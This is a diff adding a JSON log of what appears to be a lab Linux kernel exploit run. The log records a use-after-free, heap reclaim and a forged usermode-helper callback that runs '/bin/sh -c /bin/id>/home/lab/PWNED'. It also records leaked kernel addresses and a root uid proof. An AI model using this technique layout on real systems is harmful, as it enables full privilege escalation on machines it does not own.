@@ -1,0 +1,114 @@
+{
+ "phase": {
+  "0": {
+   "clid": "c0180a6bc007f42b",
+   "carrier": "c0180a6bc007f42b0100000000000000",
+   "opensid": "c0180a6bc007f42b0200000000000000",
+   "open_st": 0
+  },
+  "1": {
+   "vsid": "c0180a6bc007f42b0300000000000000",
+   "session": "0xffff971cb6b0e800",
+   "live": 84,
+   "page": "0xffff971c82f07000",
+   "run": 31,
+   "A": "0xffff971c82f07780",
+   "S": "0xffff971c82f077c0",
+   "T": "0xffff971c82f07800"
+  },
+  "A_freed": {
+   "addr": "0xffff971c82f07780",
+   "freep": "a3cb6a2d048e29ac"
+  },
+  "2": {
+   "sockets": 56,
+   "x_client": "c0180a6bf807f42b",
+   "x_sid": "c0180a6bf807f42b3c00000000000000",
+   "A": "0xffff971c82f07780",
+   "xp": "0xffff971c8da75000",
+   "ses": "0xffff971c829000c0",
+   "cb": "0xffffffffc07ede10",
+   "head": "0xffff971c8da751e0",
+   "next": "0xffff971c82f07798",
+   "prev": "0xffff971c82f07798",
+   "singleton": true,
+   "S_live": true,
+   "T_live": true
+  },
+  "freelist": {
+   "chain_ok": true,
+   "random": "0xc5e7e8631fd345c",
+   "tail": [
+    "0xffff971c82f07800"
+   ]
+  },
+  "3": {
+   "ok": true,
+   "opens": 5,
+   "chunks": {
+    "A": {
+     "addr": "0xffff971c82f07780",
+     "kind": "A",
+     "hex": "580190821c97ffff580190821c97ffff0050a78d1c97ffff"
+    },
+    "S": {
+     "addr": "0xffff971c82f077c0",
+     "kind": "S",
+     "hex": "d153e79cffffffff0078f0821c97ffff1878f0821c97ffff"
+    },
+    "T": {
+     "addr": "0xffff971c82f07800",
+     "kind": "T",
+     "hex": "d153e79cffffffff2078f0821c97ffff2478f0821c97ffff"
+    }
+   },
+   "head": {
+    "addr": "0xffff971c8da751e0",
+    "next": "0xffff971c82f07798",
+    "prev": "0xffff971c82f07798"
+   }
+  },
+  "preflight": {
+   "head.next == A+0x18": true,
+   "head.prev == A+0x18": true,
+   "A.list.next == head": true,
+   "A.list.prev == head": true,
+   "A.callback == call_usermodehelper_exec_work": true,
+   "A.complete (u+0x20 == A+0x38) == 0": true,
+   "S.path == /bin/sh": true,
+   "S.argv == T": true,
+   "S.envp == T+0x18 (a NULL)": true,
+   "S.wait == 0": true,
+   "S.init == 0": true,
+   "S.cleanup == 0": true,
+   "T.argv[0] == /bin/sh": true,
+   "T.argv[1] == T+0x20 (\"-c\")": true,
+   "T.argv[2] == T+0x24 (cmd)": true,
+   "T.argv[3] == NULL": true,
+   "T[0x20] == \"-c\\0\"": true,
+   "T[0x24] == cmd b'/bin/id>/home/lab/PWNED'": true,
+   "rodata[0xffffffff9ce753d1] == \"/bin/sh\\0\"": true
+  },
+  "4": {
+   "proof": "uid=0(root) gid=0(root) groups=0(root)\n",
+   "new_dmesg": [],
+   "suspicious": [],
+   "post": {
+    "0xffff971c82f07780": "580190821c97ffff580190821c97ffff0050a78d1c97ffff000000000000000000000000000000000000000000000000000000000000000000c1da9dffffffff",
+    "0xffff971c82f077c0": "00000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000301000000530000",
+    "0xffff971c82f07800": "d153e79cffffffff2078f0821c97ffff2478f0821c97ffff00000000000000002d63001d2f62696e2f69643e2f686f6d652f6c61622f50574e45440000000000"
+   },
+   "alive": 0,
+   "uid0": true
+  }
+ },
+ "findings": [],
+ "risks": [],
+ "evidence": {
+  "slide": "0x1ae00000",
+  "_text": "0xffffffff9be00000",
+  "call_usermodehelper_exec_work": "0xffffffff9be9cdc0",
+  "/bin/sh": "0xffffffff9ce753d1"
+ },
+ "elapsed": 3.8
+}
